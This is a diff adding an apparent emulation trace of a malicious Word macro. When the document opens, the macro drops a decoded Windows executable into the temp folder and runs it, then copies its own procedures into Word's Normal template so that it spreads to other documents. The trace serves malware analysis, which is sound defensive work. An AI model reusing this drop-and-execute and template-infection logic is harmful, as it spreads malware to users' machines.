@@ -1,0 +1,49 @@
+== Unified Trace ==
+DOC:document                                     , Load              , opened Word 97-2003 document (.doc); container: CFB compound file
+DOC:document                                     , RuntimeWarning    , VBA module ThisDocument warning: source decompression failed at offset 860247 in "/Macros/VBA/ThisDocument": invalid input: invalid VBA compression chunk signature in header 0x617A; bytes: 01 0B B6 00 41 74 74 72 69 62 75 74 00 65 20 56
+DOC:document                                     , RuntimeWarning    , VBA project 1 selected P-code execution because source/P-code mismatch or protected source without a standard auto-entrypoint was detected
+DOC:document                                     , EmulationFlow     , VBA P-code flow: exact; entrypoint: ThisDocument::document_open
+VBA-PCode:ThisDocument:1682::document_open       , CallEvaluation    , runblackice()
+VBA-PCode:ThisDocument:1597::runblackice         , HostAction        , kernel32!GetTempPathA(260, strTempPath)
+WINRT                                            , CallDLL           , kernel32.GetTempPathA(nBufferLength=260,lpBuffer=strTempPath) -> 16 [FullEvaluation]
+VBA-PCode:ThisDocument:1597::runblackice         , StringValue       , strTempPath -> "C:\\Windows\\Temp\\"
+VBA-PCode:ThisDocument:1597::runblackice         , FullEvaluation    , ret -> 16
+VBA-PCode:ThisDocument:1598::runblackice         , FullEvaluation    , ret -> 16
+VBA-PCode:ThisDocument:1598::runblackice         , HostAction        , kernel32!GetTempFileNameA("C:\\Windows\\Temp\\", "bk_", 0, strTempFileName)
+WINRT                                            , CallDLL           , kernel32.GetTempFileNameA(lpPathName="C:\\Windows\\Temp\\",lpPrefixString="bk_",uUnique=0,lpTempFileName=strTempFileName) -> TRUE [FullEvaluation]
+VBA-PCode:ThisDocument:1598::runblackice         , StringValue       , strTempFileName -> "C:\\Windows\\Temp\\bk_0000.tmp"
+VBA-PCode:ThisDocument:1598::runblackice         , FullEvaluation    , ret -> 1
+VBA-PCode:ThisDocument:1599::runblackice         , HostAction        , kernel32!CreateFileA("C:\\Windows\\Temp\\bk_0000.tmp", 1073741824, 0, 0, 2, 0, 0)
+WINRT                                            , CallDLL           , kernel32.CreateFileA(lpFileName="C:\\Windows\\Temp\\bk_0000.tmp",dwDesiredAccess=0x40000000,dwShareMode=0x0,lpSecurityAttributes=0x0,dwCreationDisposition=2,dwFlagsAndAttributes=0x0,hTemplateFile=0) -> 0x1 [FullEvaluation]
+VBA-PCode:ThisDocument:1599::runblackice         , FullEvaluation    , hFile -> 1
+VBA-PCode:ThisDocument:1603::runblackice         , FullEvaluation    , n -> 1
+VBA-PCode:ThisDocument:1603::runblackice         , FullEvaluation    , decoded_filestring -> BYTES[607248](sha256=a93493099f9f4655127c8b74bedfa52a6561e57490d565b70c1bef3d34d4942d, preview=4D 5A 00 00 00 00 00 00 00 00 00 00 50 45 00 00 4C 01 02 00 46 53 47 21 00 00 00 00 00 00 00 00)
+VBA-PCode:ThisDocument:1626::runblackice         , HostAction        , WriteFile(1, BYTES[607248](sha256=a93493099f9f4655127c8b74bedfa52a6561e57490d565b70c1bef3d34d4942d, preview=4D 5A 00 00 00 00 00 00 00 00 00 00 50 45 00 00 4C 01 02 00 46 53 47 21 00 00 00 00 00 00 00 00), 607248, NumberofBytesWritten, 0)
+WINRT                                            , CallDLL           , kernel32.WriteFile(hFile=1,lpBuffer=BYTES[607248](sha256=a93493099f9f4655127c8b74bedfa52a6561e57490d565b70c1bef3d34d4942d, preview=4D 5A 00 00 00 00 00 00 00 00 00 00 50 45 00 00 4C 01 02 00 46 53 47 21 00 00 00 00 00 00 00 00),nNumberOfBytesToWrite=607248,lpNumberOfBytesWritten=NumberofBytesWritten,lpOverlapped=0x0) -> TRUE [FullEvaluation]
+VBA-PCode:ThisDocument:1626::runblackice         , FullEvaluation    , ret -> 1
+VBA-PCode:ThisDocument:1637::runblackice         , FullEvaluation    , hFile -> 1
+VBA-PCode:ThisDocument:1637::runblackice         , HostAction        , kernel32!CloseHandle(1)
+WINRT                                            , CallDLL           , kernel32.CloseHandle(hObject=1) -> TRUE [FullEvaluation]
+VBA-PCode:ThisDocument:1638::runblackice         , HostAction        , Shell("C:\\Windows\\Temp\\bk_0000.tmp")
+VBA-PCode:ThisDocument:1683::document_open       , CallEvaluation    , infectnormal()
+VBA-PCode:ThisDocument:1661::infectnormal        , FullEvaluation    , ncodemodule[VBE.CodeModule] -> NormalTemplate.VBProject.vbcomponents(1).codemodule
+VBA-PCode:ThisDocument:1663::infectnormal        , FullEvaluation    , tcodemodule[VBE.CodeModule] -> ThisDocument.VBProject.vbcomponents(1).codemodule
+VBA-PCode:ThisDocument:1664::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, "end sub")
+VBA-PCode:ThisDocument:1665::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, "infectdocument")
+VBA-PCode:ThisDocument:1666::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, "private sub document_open()")
+VBA-PCode:ThisDocument:1667::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, "end sub")
+VBA-PCode:ThisDocument:1668::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, "infectdocument")
+VBA-PCode:ThisDocument:1669::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, "private sub document_new()")
+VBA-PCode:ThisDocument:1670::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].ProcStartLine("infectnormal", vbext_pk_Proc)
+VBA-PCode:ThisDocument:1671::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].ProcCountLines("infectnormal", vbext_pk_Proc)
+VBA-PCode:ThisDocument:1672::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, tcodemodule.Lines(startline, nlines))
+VBA-PCode:ThisDocument:1672::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].Lines(startline, nlines)
+VBA-PCode:ThisDocument:1673::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].ProcStartLine("infectdocument", vbext_pk_Proc)
+VBA-PCode:ThisDocument:1674::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].ProcCountLines("infectdocument", vbext_pk_Proc)
+VBA-PCode:ThisDocument:1675::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, tcodemodule.Lines(startline, nlines))
+VBA-PCode:ThisDocument:1675::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].Lines(startline, nlines)
+VBA-PCode:ThisDocument:1676::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].ProcCountLines("runblackice", vbext_pk_Proc)
+VBA-PCode:ThisDocument:1676::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].ProcStartLine("runblackice", vbext_pk_Proc)
+VBA-PCode:ThisDocument:1677::infectnormal        , HostAction        , ncodemodule[VBE.CodeModule].insertlines(1, tcodemodule.Lines(1, nlines))
+VBA-PCode:ThisDocument:1677::infectnormal        , HostAction        , tcodemodule[VBE.CodeModule].Lines(1, nlines)
+VBA-PCode:ThisDocument:1678::infectnormal        , HostAction        , NormalTemplate.Save
